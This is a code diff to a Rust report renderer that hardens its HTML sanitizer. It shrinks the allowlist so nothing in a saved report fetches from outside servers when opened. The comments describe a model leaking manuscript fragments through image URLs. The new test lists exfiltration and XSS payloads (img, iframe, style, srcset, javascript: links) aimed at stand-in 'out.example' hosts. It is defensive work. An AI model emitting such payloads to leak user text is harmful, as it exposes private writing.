@@ -127,7 +127,10 @@ fn latex_to_unicode(s: &str) -> String {
 }
 
 /// 일관성 점검 리포트(마크다운)를 안전한 HTML로 렌더(§10). 테이블·취소선 지원,
-/// 간단한 LaTeX는 유니코드로 정리, 최종적으로 ammonia로 XSS 정화.
+/// 간단한 LaTeX는 유니코드로 정리, 최종적으로 ammonia로 정화한다.
+///
+/// 아래 태그만 남긴다 — 그림·틀·스타일처럼 **화면을 여는 것만으로 바깥을 부르는 것**은 없다 (D-327). 모델이 원고
+/// 조각을 그림 주소에 실어 내보낼 수 있고, 저장된 리포트는 열 때마다 되풀이된다. 링크는 http(s)·mailto 만 남긴다.
 pub fn render_report_html(md: &str) -> String {
     use pulldown_cmark::{html, Options, Parser};
     let cleaned = latex_to_unicode(md);
@@ -137,7 +140,17 @@ pub fn render_report_html(md: &str) -> String {
     let parser = Parser::new_ext(&cleaned, opts);
     let mut raw_html = String::new();
     html::push_html(&mut raw_html, parser);
-    ammonia::clean(&raw_html)
+    const TAGS: [&str; 26] = [
+        "h1", "h2", "h3", "h4", "h5", "h6", "p", "br", "hr", "strong", "em", "b", "i", "del", "code", "pre", "blockquote",
+        "ul", "ol", "li", "table", "thead", "tbody", "tr", "th", "td",
+    ];
+    ammonia::Builder::default()
+        .tags(TAGS.into_iter().chain(["a"]).collect())
+        .url_schemes(["http", "https", "mailto"].into_iter().collect())
+        .url_relative(ammonia::UrlRelative::Deny)
+        .link_rel(Some("noopener noreferrer nofollow"))
+        .clean(&raw_html)
+        .to_string()
 }
 
 /// 기획 AI 초안 프롬프트 — 제목·장르·아이디어로 로그라인/시놉시스/톤을 JSON으로.
@@ -1196,6 +1209,35 @@ mod tests {
         assert!(html.contains("강도") && html.contains("공포"), "수식 내용 보존: {html}");
         // XSS 정화: script 태그는 제거된다.
         assert!(!html.contains("<script"), "스크립트 정화: {html}");
+    }
+
+    /// 저장된 리포트를 열 때 바깥 서버를 저절로 부르는 것이 남지 않는다 — 모델이 원고 조각을 주소에 실어 내보낼 수 있다.
+    #[test]
+    fn report_html_never_loads_anything_from_outside() {
+        for md in [
+            "![그림](https://밖.example/?q=원고)", "![그림][r]\n\n[r]: https://out.example/a.png", "<img src=https://out.example/a>",
+            "<img srcset='https://out.example/a 2x'>", "<video src=https://out.example/a poster=https://out.example/b></video>",
+            "<audio src=https://out.example/a></audio>", "<picture><source srcset=https://out.example/a></picture>",
+            "<iframe src=https://out.example></iframe>", "<object data=https://out.example></object>", "<embed src=https://out.example>",
+            "<link rel=stylesheet href=https://out.example/a.css>", "<style>@import 'https://out.example/a'</style>",
+            "<svg><image href=https://out.example/a /></svg>", "<table background=https://out.example/a><tr><td>칸</td></tr></table>",
+            "<p style=\"background:url(https://out.example/a)\">글</p>", "<input type=image src=https://out.example/a>", "<base href=https://out.example>",
+        ] {
+            let html = render_report_html(md);
+            assert!(!html.contains("example"), "{md} → {html}");
+        }
+        // 누를 때만 여는 링크는 남기되, 어디서 왔는지 알리지 않는다.
+        let html = render_report_html("[자료](https://out.example/a) <a href='https://out.example/b' target=_blank ping=https://out.example/p>나</a>");
+        assert_eq!(html.matches("rel=\"noopener noreferrer nofollow\"").count(), 2, "{html}");
+        assert!(!html.contains("ping"), "{html}");
+        for bad in ["[나쁨](javascript:alert(1))", "[나쁨](data:text/html,x)", "[나쁨](//out.example/a)"] {
+            assert!(!render_report_html(bad).contains("href"), "{bad}");
+        }
+        // 리포트에 쓰는 모양은 그대로다.
+        let html = render_report_html("## 제목\n\n1. **굵게** *기울임* ~~지움~~ `글자`\n\n- 줄\n\n> 인용\n\n---\n\n```\n글\n```\n\n| 가 |\n|:-:|\n| 나 |");
+        for tag in ["<h2>", "<ol>", "<strong>", "<em>", "<del>", "<code>", "<ul>", "<blockquote>", "<hr>", "<pre>", "<table>", "<th", "<td"] {
+            assert!(html.contains(tag), "{tag}: {html}");
+        }
     }
 
     #[test]
